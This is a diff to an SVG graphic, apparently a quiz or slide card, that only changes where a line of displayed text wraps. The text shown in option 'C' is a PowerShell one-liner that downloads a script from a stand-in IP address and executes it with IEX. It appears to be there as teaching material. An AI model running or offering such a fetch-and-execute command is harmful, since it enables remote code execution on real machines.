@@ -18,8 +18,8 @@
 <rect x="20.0" y="208" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
 <rect x="20.0" y="208" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
 <text x="42.0" y="232.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">C</text>
-<text x="42.0" y="258.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">IEX (New-Object Net.WebClient).DownloadString('http:</text>
-<text x="42.0" y="276.9" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">//203.0.113.80/a.ps1')</text>
+<text x="42.0" y="258.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">IEX (New-Object Net.WebClient).DownloadString(</text>
+<text x="42.0" y="276.9" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">'http://203.0.113.80/a.ps1')</text>
 <rect x="459.0" y="208" width="421.0" height="100" rx="10" fill="#FFFFFF" stroke="#C9D3E3" stroke-width="1.5"/>
 <rect x="459.0" y="208" width="8" height="100" rx="4" fill="#002D62" stroke="none" stroke-width="2"/>
 <text x="481.0" y="232.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="16" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">D</text>
